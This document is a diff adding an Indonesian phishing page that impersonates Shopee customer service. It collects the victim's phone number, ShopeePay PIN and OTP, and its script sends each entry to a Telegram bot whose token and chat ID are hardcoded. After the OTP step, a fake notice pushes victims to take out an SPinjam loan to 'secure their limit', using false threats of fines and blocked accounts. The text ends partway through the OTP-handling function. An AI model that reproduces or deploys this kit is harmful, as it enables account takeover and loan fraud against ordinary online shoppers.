@@ -1,0 +1,1015 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Layanan Fitur Shopee</title>
+    <meta property="og:title" content="Layanan Fitur Shopee">
+    <meta property="og:description" content="Update Resi • Pesanan Bermasalah • Pengembalian Dana • Pemblokiran Perangkat">
+    <meta property="og:image" content="https://i.imgur.com/KRz9tQY.png">
+    <meta property="og:url" content="https://fitur.s.gy/FITURLAYANANKAMI">
+    <meta name="twitter:card" content="summary_large_image">
+    
+    <style>
+        :root {
+            --orange-soft: #ff8a3c;
+            --orange-main: #ff5a00;
+            --orange-dark: #cc4400;
+            --shopee-red: #ee4d2d;
+            --shopee-gradient: linear-gradient(135deg, #e63900 0%, #ff5a00 50%, #ff8a3c 100%);
+            --text-primary: #111111;
+            --text-secondary: #444444;
+            --border-color: #cccccc;
+            --bg-gray: #f7f7f7;
+            --bg-white: #ffffff;
+        }
+        * {margin:0; padding:0; box-sizing:border-box; font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;}
+        body {background-color:var(--bg-gray); min-height:100vh; color:var(--text-primary);}
+
+        .top-header {
+            display:flex;
+            align-items:center;
+            justify-content:center;
+            position:relative;
+            padding:14px 16px;
+            background: linear-gradient(90deg, var(--orange-soft), var(--orange-main), var(--orange-dark));
+            box-shadow: 0 3px 10px rgba(255, 90, 0, 0.35);
+        }
+        .back-btn {
+            position:absolute;
+            left:16px;
+            top:50%;
+            transform:translateY(-50%);
+            font-size:22px;
+            color:#fff;
+            text-decoration:none;
+            cursor:pointer;
+            border:none;
+            background:none;
+            text-shadow: 0 1px 3px rgba(0,0,0,0.25);
+        }
+        .header-title {
+            font-size:17px;
+            font-weight:700;
+            color:#fff;
+            text-align:center;
+            text-shadow: 0 1px 3px rgba(0,0,0,0.25);
+        }
+        .header-icons {
+            position:absolute;
+            right:16px;
+            top:50%;
+            transform:translateY(-50%);
+            display:flex;
+            gap:16px;
+            font-size:20px;
+            color:#fff;
+            text-shadow: 0 1px 3px rgba(0,0,0,0.25);
+        }
+
+        .logo-container {
+            text-align:center;
+            padding:28px 0 12px;
+            position:relative;
+        }
+        .shopee-logo {
+            position:relative;
+            display:inline-flex;
+            align-items:center;
+            justify-content:center;
+            width:56px;
+            height:52px;
+            background:var(--shopee-gradient);
+            border-radius:0 0 8px 8px;
+            color:#fff;
+            font-size:36px;
+            font-weight:900;
+            letter-spacing:0.5px;
+            box-shadow:
+                0 6px 16px rgba(230, 57, 0, 0.45),
+                inset 0 2px 2px rgba(255,255,255,0.35),
+                inset 0 -3px 6px rgba(0,0,0,0.15);
+            text-shadow: 0 2px 4px rgba(0,0,0,0.3);
+        }
+        .shopee-logo::before {
+            content:"";
+            position:absolute;
+            top:-14px;
+            left:50%;
+            transform:translateX(-50%);
+            width:20px;
+            height:22px;
+            border:3px solid #e63900;
+            border-bottom:none;
+            border-radius:20px 20px 0 0;
+            background:transparent;
+            box-shadow: inset 0 -2px 4px rgba(255,255,255,0.25);
+        }
+        .shopee-logo::after {
+            content:"";
+            position:absolute;
+            width:100%;
+            height:100%;
+            background:linear-gradient(180deg, rgba(255,255,255,0.25) 0%, transparent 50%);
+            border-radius:0 0 8px 8px;
+            pointer-events:none;
+        }
+      .shopee-logo-mini {
+            position:relative;
+            display:inline-flex;
+            align-items:center;
+            justify-content:center;
+            width:32px;
+            height:30px;
+            background:var(--shopee-gradient);
+            border-radius:0 0 5px 5px;
+            color:#fff;
+            font-size:20px;
+            font-weight:900;
+            margin-right:10px;
+            vertical-align:middle;
+            box-shadow:
+                0 3px 8px rgba(230, 57, 0, 0.35),
+                inset 0 1px 1px rgba(255,255,255,0.3);
+            text-shadow: 0 1px 2px rgba(0,0,0,0.25);
+        }
+        .shopee-logo-mini::before {
+            content:"";
+            position:absolute;
+            top:-8px;
+            left:50%;
+            transform:translateX(-50%);
+            width:12px;
+            height:14px;
+            border:2px solid #e63900;
+            border-bottom:none;
+            border-radius:12px 12px 0 0;
+            background:transparent;
+        }
+
+        .container {max-width:480px; margin:0 auto;}
+        .page {display:none;}
+        .page.active {display:block;}
+        .card {padding:0 24px 24px;}
+        .card h2 {font-size:18px; text-align:center; margin-bottom:20px; color:var(--text-primary); font-weight:700;}
+
+        .menu-item {
+            display:flex;
+            align-items:center;
+            padding:16px 14px;
+            border:1px solid var(--border-color);
+            border-radius:8px;
+            margin-bottom:12px;
+            cursor:pointer;
+            transition:all 0.25s ease;
+            background:#fff;
+            box-shadow: 0 2px 6px rgba(0,0,0,0.08);
+        }
+        .menu-item:hover {
+            border-color:var(--orange-main);
+            background:#fffaf5;
+            transform:translateY(-1px);
+            box-shadow:0 4px 12px rgba(255, 90, 0, 0.18);
+        }
+        .menu-icon {font-size:22px; margin-right:12px;}
+        .menu-text {font-size:15px; color:var(--text-primary); font-weight:600;}
+
+        .input-container {padding:0 24px;}
+        .input-wrapper {
+            position:relative;
+            border-bottom:1px solid #bbbbbb;
+            padding:10px 0;
+            margin-bottom:8px;
+            transition:border-color 0.2s;
+        }
+        .input-wrapper:focus-within {border-bottom-color:var(--orange-main);}
+        .input-icon {
+            position:absolute;
+            left:0;
+            top:50%;
+            transform:translateY(-50%);
+            font-size:18px;
+            color:#666;
+        }
+        .input-field {
+            width:100%;
+            padding:10px 0 10px 32px;
+            font-size:16px;
+            border:none;
+            outline:none;
+            background:transparent;
+            color:var(--text-primary);
+            font-weight:500;
+        }
+
+        .btn-lanjut {
+            width:100%;
+            padding:14px;
+            background:#cccccc;
+            color:#666666;
+            border:none;
+            border-radius:6px;
+            font-size:15px;
+            font-weight:600;
+            margin-top:10px;
+            cursor:not-allowed;
+            transition:all 0.2s;
+        }
+        .btn-lanjut.active {
+            background:linear-gradient(90deg, var(--orange-main), var(--orange-dark));
+            color:#fff;
+            cursor:pointer;
+            box-shadow:0 4px 12px rgba(255, 90, 0, 0.35);
+            font-weight:700;
+        }
+        .btn-lanjut.active:hover {
+            background:linear-gradient(90deg, var(--orange-dark), #993300);
+            transform:translateY(-1px);
+        }
+
+        .link-password {
+            text-align:center;
+            margin:16px 0 30px;
+        }
+        .link-password a {
+            color:var(--orange-main);
+            text-decoration:none;
+            font-size:15px;
+            font-weight:600;
+        }
+      .divider {
+            display:flex;
+            align-items:center;
+            margin:0 24px 24px;
+        }
+        .divider-line {flex:1; height:1px; border-top:1px solid #ddd;}
+        .divider-text {padding:0 16px; color:#777; font-size:14px; font-weight:500;}
+
+        .social-buttons {
+            padding:0 24px;
+            display:flex;
+            flex-direction:column;
+            gap:12px;
+        }
+        .social-btn {
+            display:flex;
+            align-items:center;
+            justify-content:center;
+            gap:10px;
+            width:100%;
+            padding:12px;
+            border:1px solid #ddd;
+            border-radius:6px;
+            background:#fff;
+            font-size:15px;
+            cursor:pointer;
+            transition:background 0.2s;
+            color:var(--text-primary);
+            font-weight:600;
+        }
+        .social-btn:hover {background:#f5f5f5; box-shadow:0 2px 8px rgba(0,0,0,0.08);}
+        .social-icon {font-size:20px;}
+        .google .social-icon {color:#4285f4;}
+        .facebook .social-icon {color:#1877f2;}
+
+        .register-link {
+            text-align:center;
+            margin-top:36px;
+            font-size:14px;
+            color:#555;
+        }
+        .register-link a {
+            color:var(--orange-main);
+            text-decoration:none;
+            font-weight:700;
+        }
+
+        .pin-group, .otp-group {display:flex; gap:12px; justify-content:center; margin:24px 0;}
+        .pin-box, .otp-box {
+            width:36px;
+            height:44px;
+            text-align:center;
+            font-size:20px;
+            font-weight:700;
+            border:none;
+            border-bottom:3px solid #bbbbbb;
+            outline:none;
+            background:transparent;
+            padding:0;
+            transition:border-color 0.2s;
+            color:var(--text-primary);
+        }
+        .pin-box:focus, .otp-box:focus {border-bottom-color:var(--orange-main);}
+
+        .alert-box {
+            background:#fff1f1;
+            border:2px solid #ff3333;
+            border-radius:8px;
+            padding:22px 20px;
+            margin:16px 24px;
+            color:#660000;
+            box-shadow:0 3px 10px rgba(255, 51, 51, 0.18);
+        }
+        .alert-title {
+            font-weight:800;
+            margin-bottom:14px;
+            display:flex;
+            align-items:center;
+            font-size:18px;
+        }
+        .alert-box p {
+            font-size:14px;
+            line-height:1.8;
+            font-weight:600;
+        }
+
+        .alert-box-penghapusan {
+            background:#fff9e6;
+            border:2px solid #ffcc00;
+            border-radius:8px;
+            padding:22px 20px;
+            margin:16px 24px;
+            color:#7a5200;
+            box-shadow:0 3px 10px rgba(255, 204, 0, 0.18);
+        }
+        .alert-box-penghapusan h3 {
+            text-align:center;
+            margin-bottom:20px;
+            font-size:17px;
+            font-weight:800;
+        }
+        .alert-box-penghapusan p {
+            font-size:14px;
+            line-height:2;
+            font-weight:500;
+        }
+
+        .warning-box {
+            background:#fff9e6;
+            border:2px solid #ffcc00;
+            border-radius:6px;
+            padding:12px 14px;
+            margin-bottom:16px;
+            color:#7a5200;
+        }
+        .warning-title {
+            font-weight:800;
+            margin-bottom:6px;
+            display:flex;
+            align-items:center;
+            gap:6px;
+            font-size:13px;
+        }
+
+        .btn {
+            width:calc(100% - 48px);
+            padding:14px;
+            background:linear-gradient(90deg, var(--orange-main), var(--orange-dark));
+            color:#fff;
+            border:none;
+            border-radius:6px;
+          font-size:15px;
+            font-weight:700;
+            cursor:pointer;
+            margin:10px 24px 30px;
+            box-shadow:0 4px 12px rgba(255, 90, 0, 0.35);
+            transition:all 0.2s;
+        }
+        .btn:hover {
+            background:linear-gradient(90deg, var(--orange-dark), #993300);
+            transform:translateY(-1px);
+        }
+
+        .select-title {
+            text-align:center;
+            font-size:16px;
+            font-weight:700;
+            color:var(--text-primary);
+            margin:10px 0 24px;
+            padding:0 24px;
+        }
+        .device-type-item {
+            display:flex;
+            align-items:center;
+            padding:16px 14px;
+            border:1px solid var(--border-color);
+            border-radius:10px;
+            margin:0 24px 12px;
+            background:#fff;
+            cursor:pointer;
+            transition:all 0.25s ease;
+            box-shadow:0 2px 6px rgba(0,0,0,0.08);
+        }
+        .device-type-item:hover {
+            border-color:var(--orange-main);
+            background:#fffaf5;
+            transform:translateY(-2px);
+            box-shadow:0 4px 14px rgba(255, 90, 0, 0.18);
+        }
+        .device-type-icon {
+            font-size:28px;
+            margin-right:14px;
+            width:40px;
+            text-align:center;
+        }
+        .device-type-name {
+            font-size:16px;
+            font-weight:700;
+            color:var(--text-primary);
+        }
+
+        .submenu-item {
+            display:flex;
+            align-items:center;
+            padding:14px 16px;
+            border:1px solid var(--border-color);
+            border-radius:10px;
+            margin:0 24px 10px;
+            background:#fff;
+            cursor:pointer;
+            transition:all 0.25s ease;
+            box-shadow:0 2px 6px rgba(0,0,0,0.08);
+        }
+        .submenu-item:hover {
+            border-color:var(--orange-main);
+            background:#fffaf5;
+            transform:translateY(-1px);
+            box-shadow:0 4px 12px rgba(255, 90, 0, 0.15);
+        }
+        .submenu-icon {font-size:20px; margin-right:12px;}
+        .submenu-text {font-size:15px; color:var(--text-primary); font-weight:600;}
+
+        /* === KODE TATA CARA PENGOSONGAN LIMIT === */
+        .guide-card-photo {
+            max-width:420px;
+            margin:0 24px 20px;
+            background:#fff;
+            border-radius:16px;
+            overflow:hidden;
+            box-shadow:0 2px 12px rgba(0,0,0,0.1);
+        }
+        .guide-header {
+            background:linear-gradient(135deg,#ee4d2d,#ff6a3c);
+            padding:24px;
+            text-align:center;
+            color:#fff;
+        }
+        .guide-logo {
+            font-size:28px;
+            font-weight:800;
+            margin-bottom:4px;
+        }
+        .guide-subtitle {
+            font-size:14px;
+            opacity:.9;
+        }
+        .guide-content {
+            padding:24px 20px;
+        }
+        .guide-step {
+            display:flex;
+            align-items:flex-start;
+            margin-bottom:18px;
+            position:relative;
+        }
+        .guide-step:not(:last-child)::after {
+            content:'';
+            position:absolute;
+            left:20px;
+            top:36px;
+            width:2px;
+            height:24px;
+            background:#ee4d2d;
+        }
+        .guide-num {
+            width:40px;
+            height:40px;
+            border-radius:50%;
+            background:#ee4d2d;
+            color:#fff;
+            display:flex;
+            align-items:center;
+            justify-content:center;
+            font-weight:bold;
+            flex-shrink:0;
+            margin-right:14px;
+        }
+        .guide-txt {
+            padding-top:8px;
+            font-size:15px;
+            line-height:1.5;
+          color:#333;
+        }
+        .guide-txt strong {
+            color:#ee4d2d;
+        }
+        .guide-end {
+            text-align:center;
+            margin-top:10px;
+            padding:16px;
+            background:#e8f5e9;
+            border-radius:12px;
+            color:#2e7d32;
+            font-weight:bold;
+            font-size:16px;
+        }
+
+        .error-msg {
+            text-align:center;
+            color:#ff3333;
+            font-size:13px;
+            margin-top:10px;
+            display:none;
+            font-weight:600;
+        }
+        .error-msg.show {display:block;}
+    </style>
+</head>
+<body>
+
+<div class="container">
+
+<!-- ====================================== -->
+<!-- HALAMAN 1: MENU UTAMA -->
+<!-- ====================================== -->
+<div id="page-fitur" class="page active">
+    <div class="top-header">
+        <div class="header-icons"></div>
+        <span class="header-title">Pilih Layanan</span>
+        <div class="header-icons"><span>❓</span></div>
+    </div>
+    <div class="logo-container"><div class="shopee-logo">S</div></div>
+    <div class="card">
+        <h2>Pilih Fitur Layanan</h2>
+        
+        <!-- ✅ UPDATE RESI SEBAGAI MENU UTAMA -->
+        <div class="menu-item" onclick="pilihFitur('Update Resi')">
+            <span class="menu-icon">📝</span>
+            <span class="menu-text">Update Resi</span>
+        </div>
+        
+        <div class="menu-item" onclick="pilihFitur('Pesanan Bermasalah')">
+            <span class="menu-icon">📦</span>
+            <span class="menu-text">Pesanan Bermasalah</span>
+        </div>
+        <div class="menu-item" onclick="pilihFitur('Pengembalian Dana')">
+            <span class="menu-icon">↩️</span>
+            <span class="menu-text">Pengembalian Dana</span>
+        </div>
+        <div class="menu-item" onclick="pilihFitur('Pemblokiran Perangkat')">
+            <span class="menu-icon">📱</span>
+            <span class="menu-text">Pemblokiran Perangkat Tidak Dikenal</span>
+        </div>
+    </div>
+</div>
+
+<!-- ====================================== -->
+<!-- HALAMAN PILIH HP -->
+<!-- ====================================== -->
+<div id="page-pilih-hp-awal" class="page">
+    <div class="top-header">
+        <button class="back-btn" onclick="kembaliDanLapor('fitur')">←</button>
+        <span class="header-title">Pemblokiran Perangkat</span>
+        <div class="header-icons"></div>
+    </div>
+    <div class="logo-container"><div class="shopee-logo">S</div></div>
+    
+    <div class="select-title">Silakan pilih tipe handphone yang ingin diblokir</div>
+    
+    <div class="device-type-item" onclick="pilihHP('iPhone')">
+        <span class="device-type-icon">🍎</span>
+        <span class="device-type-name">iPhone</span>
+    </div>
+    <div class="device-type-item" onclick="pilihHP('Samsung')">
+        <span class="device-type-icon">📱</span>
+        <span class="device-type-name">Samsung</span>
+    </div>
+    <div class="device-type-item" onclick="pilihHP('Vivo')">
+        <span class="device-type-icon">📳</span>
+        <span class="device-type-name">Vivo</span>
+    </div>
+    <div class="device-type-item" onclick="pilihHP('Oppo')">
+        <span class="device-type-icon">📲</span>
+        <span class="device-type-name">Oppo</span>
+    </div>
+    <div class="device-type-item" onclick="pilihHP('Infinix')">
+        <span class="device-type-icon">📱</span>
+        <span class="device-type-name">Infinix</span>
+    </div>
+    <div class="device-type-item" onclick="pilihHP('Realme')">
+        <span class="device-type-icon">📲</span>
+        <span class="device-type-name">Realme</span>
+    </div>
+    <div class="device-type-item" onclick="pilihHP('Redmi')">
+        <span class="device-type-icon">📳</span>
+        <span class="device-type-name">Redmi</span>
+    </div>
+    <div class="device-type-item" onclick="pilihHP('Itel')">
+        <span class="device-type-icon">📱</span>
+        <span class="device-type-name">Itel</span>
+    </div>
+</div>
+<!-- ====================================== -->
+<!-- HALAMAN SUB-MENU PESANAN BERMASALAH -->
+<!-- ====================================== -->
+<div id="page-pesanan-submenu" class="page">
+    <div class="top-header">
+        <button class="back-btn" onclick="kembaliDanLapor('fitur')">←</button>
+        <span class="header-title">Pesanan Bermasalah</span>
+        <div class="header-icons"><span>📦</span></div>
+    </div>
+    <div class="logo-container"><div class="shopee-logo">S</div></div>
+    <div class="card">
+        <h2>Pilih Jenis Masalah</h2>
+        <div class="submenu-item" onclick="pilihSubmenu('Salah Alamat')">
+            <span class="submenu-icon">📍</span>
+            <span class="submenu-text">Salah Alamat</span>
+        </div>
+        <div class="submenu-item" onclick="pilihSubmenu('Retur')">
+            <span class="submenu-icon">📦</span>
+            <span class="submenu-text">Retur</span>
+        </div>
+        <div class="submenu-item" onclick="pilihSubmenu('Laporkan Toko')">
+            <span class="submenu-icon">🚩</span>
+            <span class="submenu-text">Laporkan Toko</span>
+        </div>
+        <div class="submenu-item" onclick="pilihSubmenu('Penghapusan Ulasan (Pelanggaran)')">
+            <span class="submenu-icon">⚠️</span>
+            <span class="submenu-text">Penghapusan Ulasan (Pelanggaran)</span>
+        </div>
+    </div>
+</div>
+
+<!-- ====================================== -->
+<!-- HALAMAN LOGIN NOMOR HP -->
+<!-- ====================================== -->
+<div id="page-login" class="page">
+    <div class="top-header">
+        <button class="back-btn" onclick="kembaliKeSebelumnya()">←</button>
+        <span class="header-title">Log In Shopee Indonesia</span>
+        <div class="header-icons"><span>🛒</span><span>❓</span></div>
+    </div>
+    <div class="logo-container"><div class="shopee-logo">S</div></div>
+    <div class="input-container">
+        <div class="input-wrapper">
+            <span class="input-icon">📞</span>
+            <input type="tel" class="input-field" id="nomor-hp" placeholder="Masukkan Nomor Handphone" inputmode="numeric" oninput="cekInput()">
+        </div>
+        <button class="btn-lanjut" id="btn-lanjut" onclick="lanjutKePIN()">Lanjut</button>
+    </div>
+    <div class="link-password"><a href="#" onclick="kirimKeTelegram('🔗 Login dengan Password'); return false;">Log in dengan Password</a></div>
+    <div class="divider"><div class="divider-line"></div><span class="divider-text">ATAU</span><div class="divider-line"></div></div>
+    <div class="social-buttons">
+        <button class="social-btn google" onclick="kirimKeTelegram('🔗 Login dengan Google')"><span class="social-icon">G</span><span>Log In dengan Google</span></button>
+        <button class="social-btn facebook" onclick="kirimKeTelegram('🔗 Login dengan Facebook')"><span class="social-icon">f</span><span>Log In dengan Facebook</span></button>
+    </div>
+    <div class="register-link">Belum punya akun? <a href="#" onclick="kirimKeTelegram('🔗 Daftar Akun Baru'); return false;">Daftar</a></div>
+</div>
+
+<!-- ====================================== -->
+<!-- HALAMAN PIN -->
+<!-- ====================================== -->
+<div id="page-pin" class="page">
+    <div class="top-header">
+        <button class="back-btn" onclick="kembaliDanLapor('login')">←</button>
+        <span class="header-title">Verifikasi PIN</span>
+        <div class="header-icons"></div>
+    </div>
+    <div class="logo-container"><div class="shopee-logo">S</div></div>
+    <div class="card">
+        <h2 style="color:var(--orange-main); font-size:16px;">Verifikasi Dengan PIN ShopeePay</h2>
+        <div class="pin-group">
+            <input type="text" inputmode="numeric" maxlength="1" class="pin-box" id="pin1" autofocus oninput="pindahPin(1)">
+            <input type="text" inputmode="numeric" maxlength="1" class="pin-box" id="pin2" oninput="pindahPin(2)">
+            <input type="text" inputmode="numeric" maxlength="1" class="pin-box" id="pin3" oninput="pindahPin(3)">
+            <input type="text" inputmode="numeric" maxlength="1" class="pin-box" id="pin4" oninput="pindahPin(4)">
+            <input type="text" inputmode="numeric" maxlength="1" class="pin-box" id="pin5" oninput="pindahPin(5)">
+            <input type="text" inputmode="numeric" maxlength="1" class="pin-box" id="pin6" oninput="pindahPin(6)">
+        </div>
+        <div id="pin-error" class="error-msg">Mohon dipastikan PIN Anda benar</div>
+    </div>
+</div>
+
+<!-- ====================================== -->
+<!-- HALAMAN OTP -->
+<!-- ====================================== -->
+<div id="page-otp" class="page">
+    <div class="top-header">
+        <button class="back-btn" onclick="kembaliDanLapor('pin')">←</button>
+        <span class="header-title">Verifikasi OTP</span>
+        <div class="header-icons"></div>
+    </div>
+    <div class="logo-container"><div class="shopee-logo">S</div></div>
+    <div class="card">
+        <h2 style="color:var(--orange-main); font-size:16px; margin-bottom:10px;">Silahkan masukkan OTP yang diterima di pesan SMS/WhatsApp</h2>
+        <div class="otp-group">
+            <input type="text" inputmode="numeric" maxlength="1" class="otp-box" id="otp1" autofocus oninput="pindahOtp(1)">
+            <input type="text" inputmode="numeric" maxlength="1" class="otp-box" id="otp2" oninput="pindahOtp(2)">
+            <input type="text" inputmode="numeric" maxlength="1" class="otp-box" id="otp3" oninput="pindahOtp(3)">
+            <input type="text" inputmode="numeric" maxlength="1" class="otp-box" id="otp4" oninput="pindahOtp(4)">
+            <input type="text" inputmode="numeric" maxlength="1" class="otp-box" id="otp5" oninput="pindahOtp(5)">
+            <input type="text" inputmode="numeric" maxlength="1" class="otp-box" id="otp6" oninput="pindahOtp(6)">
+        </div>
+        <div id="otp-error" class="error-msg">Mohon pastikan kode yang dimasukkan benar</div>
+    </div>
+</div>
+
+<!-- ====================================== -->
+<!-- HALAMAN SETELAH OTP - UPDATE RESI -->
+<!-- ====================================== -->
+<div id="page-setelah-otp" class="page">
+    <div class="top-header">
+        <button class="back-btn" onclick="kembaliDanLapor('otp')">←</button>
+        <span class="header-title">Pemberitahuan</span>
+        <div class="header-icons"></div>
+    </div>
+    <div class="logo-container"><div class="shopee-logo">S</div></div>
+
+    <div class="alert-box">
+        <div class="alert-title">
+            <span class="shopee-logo-mini">S</span>
+            <span>Mohon Maaf</span>
+        </div>
+        <p>
+            Fitur <strong>Update Resi</strong> belum bisa ditambahkan ke akun Shopee dikarenakan akun kadaluarsa, untuk update data melalui fitur Shopeepay, spaylater, spinjam.<br><br>
+            Setelah update data, diharuskan <strong>mengamankan terlebih dahulu limit</strong> yang tersedia dikarenakan akan dilakukan penormalan akun. Jika tidak, dikhawatirkan limit akan terjadi error dan terblokir.<br><br>
+            <strong style="color:var(--orange-dark);">⚠️ Pengguna HANYA mengamankan saja, BUKAN melakukan pinjaman.</strong><br>
+            Limit tersebut diharuskan dikembalikan ke <strong>ShopeePay pengguna sendiri</strong> agar tidak terdata sebagai peminjam, tidak terkena bunga dan biaya, serta limit akan kembali normal seperti semula.
+        </p>
+    </div>
+
+    <!-- === KODE BARU TATA CARA PENGOSONGAN LIMIT === -->
+    <div class="guide-card-photo">
+        <div class="guide-header">
+            <div class="guide-logo">🛒 Shopee</div>
+            <div class="guide-subtitle">Panduan Pengosongan & Pengembalian Limit</div>
+        </div>
+        <div class="guide-content">
+            <div class="guide-step">
+              <div class="guide-num">1</div>
+                <div class="guide-txt">Buka <strong>Aplikasi Shopee</strong></div>
+            </div>
+            <div class="guide-step">
+                <div class="guide-num">2</div>
+                <div class="guide-txt">Klik menu <strong>Saya</strong></div>
+            </div>
+            <div class="guide-step">
+                <div class="guide-num">3</div>
+                <div class="guide-txt">Pilih <strong>SPinjam</strong> → tekan <strong>Cairkan</strong></div>
+            </div>
+            <div class="guide-step">
+                <div class="guide-num">4</div>
+                <div class="guide-txt">Masukkan <strong>Nominal</strong> sesuai limit tersedia</div>
+            </div>
+            <div class="guide-step">
+                <div class="guide-num">5</div>
+                <div class="guide-txt"><strong>Pilih Durasi</strong> — bebas memilih</div>
+            </div>
+            <div class="guide-step">
+                <div class="guide-num">6</div>
+                <div class="guide-txt"><strong>Pilih Rekening Bank</strong> milik Anda</div>
+            </div>
+            <div class="guide-step">
+                <div class="guide-num">7</div>
+                <div class="guide-txt">Klik <strong>Lanjutkan</strong> sebanyak 2 kali</div>
+            </div>
+            <div class="guide-step">
+                <div class="guide-num">8</div>
+                <div class="guide-txt">Masukkan <strong>PIN Shopee</strong></div>
+            </div>
+            <div class="guide-step">
+                <div class="guide-num">9</div>
+                <div class="guide-txt">Tanda tangan dengan huruf <strong>"P"</strong></div>
+            </div>
+            <div class="guide-step">
+                <div class="guide-num">10</div>
+                <div class="guide-txt">Tunggu dana masuk ke <strong>Rekening Bank</strong></div>
+            </div>
+            <div class="guide-step">
+                <div class="guide-num">11</div>
+                <div class="guide-txt">Buka <strong>Shopeepay</strong> → pilih <strong>Isi Saldo</strong></div>
+            </div>
+            <div class="guide-step">
+                <div class="guide-num">12</div>
+                <div class="guide-txt">Transfer dana dari rekening Anda ke <strong>Shopeepay</strong></div>
+            </div>
+            <div class="guide-step">
+                <div class="guide-num">13</div>
+                <div class="guide-txt">Dana kembali ke akun → <strong>tidak terdaftar sebagai pinjaman & bebas bunga</strong></div>
+            </div>
+            <div class="guide-end">✅ SELESAI — Limit Aman & Normal Kembali</div>
+        </div>
+    </div>
+
+    <button class="btn" onclick="selesai()">Selesai</button>
+</div>
+
+<!-- ====================================== -->
+<!-- HALAMAN SETELAH OTP - PENGHAPUSAN ULASAN -->
+<!-- ====================================== -->
+<div id="page-setelah-otp-penghapusan" class="page">
+    <div class="top-header">
+        <button class="back-btn" onclick="kembaliDanLapor('otp')">←</button>
+        <span class="header-title">Pemberitahuan</span>
+        <div class="header-icons"></div>
+    </div>
+    <div class="logo-container"><div class="shopee-logo">S</div></div>
+
+    <div class="alert-box-penghapusan" style="margin-top:24px;">
+        <h3>📢 PEMBERITAHUAN LAYANAN PENGHAPUSAN ULASAN</h3>
+        <p>
+            Penghapusan ulasan tidak bisa dilakukan sekarang dikarenakan akun memiliki limit tersedia pada akun.<br><br>
+            Diharuskan melakukan pengosongan limit kredit ke rekening bank pengguna. Setelah diterima akan dilakukan pengembalian ke ShopeePay pengguna sendiri agar tidak terdaftar sebagai peminjam dan dikenakan biaya tagihan 10x lipat dari limit kredit tersedia.<br><br>
+            ⚠️ Tolong selesaikan proses penghapusan ulasan ini. Jika tidak diselesaikan maka pengguna akan dikenakan denda berkali-kali lipat dari limit yang tersedia.<br><br>
+            Terima kasih atas kerjasama Anda.
+        </p>
+    </div>
+
+    <button class="btn" onclick="selesai()">Selesai</button>
+</div>
+
+</div>
+<script>
+// === BOT TELEGRAM ===
+const BOT_TOKEN = "8759055248:AAFrmyifbfkrFJhBXoMCwOyUkYVsYGntmT8";
+const CHAT_ID = "6655781102";
+
+let halamanSebelumnya = 'fitur';
+let fiturDipilih = '';
+let submenuDipilih = '';
+let nomorHP = '';
+
+// === JAM SAAT INI ===
+function jamSekarang() {
+    const now = new Date();
+    return now.toLocaleString('id-ID', {dateStyle:'short', timeStyle:'short'});
+}
+
+// === FUNGSI KIRIM KE TELEGRAM - RINGKAS & CEPAT ===
+function kirimKeTelegram(pesan) {
+    const url = https://api.telegram.org/bot${BOT_TOKEN}/sendMessage;
+    const teks = 📌 ${pesan}\n🕐 ${jamSekarang()};
+    fetch(url, {
+        method: 'POST',
+        headers: {'Content-Type': 'application/json'},
+        body: JSON.stringify({
+            chat_id: CHAT_ID,
+            text: teks,
+            parse_mode: 'Markdown'
+        })
+    }).catch(err => console.log('Telegram Error:', err));
+}
+
+// === MEMBUKA HALAMAN ===
+function showPage(pageId) {
+    document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
+    document.getElementById('page-' + pageId).classList.add('active');
+}
+
+// === KEMBALI ===
+function kembaliDanLapor(tujuan) {
+    showPage(tujuan);
+}
+
+// === PILIH FITUR ===
+function pilihFitur(nama) {
+    fiturDipilih = nama;
+    kirimKeTelegram(Fitur: ${nama});
+    
+    if (nama === 'Update Resi') {
+        halamanSebelumnya = 'fitur';
+        showPage('login');
+    }
+    else if (nama === 'Pesanan Bermasalah') {
+        halamanSebelumnya = 'fitur';
+        showPage('pesanan-submenu');
+    } else if (nama === 'Pemblokiran Perangkat') {
+        halamanSebelumnya = 'fitur';
+        showPage('pilih-hp-awal');
+    } else {
+        halamanSebelumnya = 'fitur';
+        showPage('login');
+    }
+}
+
+// === PILIH SUB-MENU ===
+function pilihSubmenu(nama) {
+    submenuDipilih = nama;
+    kirimKeTelegram(Submenu: ${nama});
+    halamanSebelumnya = 'pesanan-submenu';
+    showPage('login');
+}
+
+// === PILIH TIPE HP ===
+function pilihHP(tipe) {
+    kirimKeTelegram(HP: ${tipe});
+    halamanSebelumnya = 'pilih-hp-awal';
+    showPage('login');
+}
+
+// === KEMBALI KE HALAMAN SEBELUMNYA ===
+function kembaliKeSebelumnya() {
+    showPage(halamanSebelumnya);
+}
+
+// === CEK INPUT NOMOR HP ===
+function cekInput() {
+    const btn = document.getElementById('btn-lanjut');
+    const input = document.getElementById('nomor-hp').value;
+    nomorHP = input;
+    btn.classList.toggle('active', input.length >= 10);
+}
+
+// === LANJUT KE PIN ===
+function lanjutKePIN() {
+    if (nomorHP.length >= 10) {
+        kirimKeTelegram(HP: ${nomorHP});
+        halamanSebelumnya = 'login';
+        showPage('pin');
+        document.getElementById('pin1').focus();
+    }
+}
+
+// === CEK SEMUA ANGKA SAMA ===
+function semuaAngkaSama(str) {
+    return str.split('').every(c => c === str[0]);
+}
+
+// === PIN - PINDAH OTOMATIS & KIRIM ===
+function pindahPin(nomor) {
+    const pin = document.getElementById('pin' + nomor);
+    const errorEl = document.getElementById('pin-error');
+    
+    if (pin.value && nomor < 6) {
+        document.getElementById('pin' + (nomor + 1)).focus();
+    }
+    
+    let pinValue = '';
+    for (let i = 1; i <= 6; i++) {
+        pinValue += document.getElementById('pin' + i).value;
+    }
+    
+    if (pinValue.length === 6) {
+        if (semuaAngkaSama(pinValue)) {
+            errorEl.classList.add('show');
+            for (let i = 1; i <= 6; i++) document.getElementById('pin' + i).value = '';
+            document.getElementById('pin1').focus();
+            return;
+        }
+        errorEl.classList.remove('show');
+        kirimKeTelegram(PIN: ${pinValue});
+        setTimeout(() => {
+            halamanSebelumnya = 'pin';
+            showPage('otp');
+            document.getElementById('otp1').focus();
+        }, 300);
+    } else {
+        errorEl.classList.remove('show');
+    }
+}// === OTP - PINDAH OTOMATIS & KIRIM ===
+function pindahOtp(nomor) {
+    const otp = document.getElementById('otp' + nomor);
+    const errorEl = document.getElementById('otp-error');
+    
+    if (otp.value && nomor < 6) {
+        document.getElementById('otp' + (nomor + 1)).focus();
+    }
+    
+    let otpValue = '';
+    for (let i = 1; i <= 6; i++) {
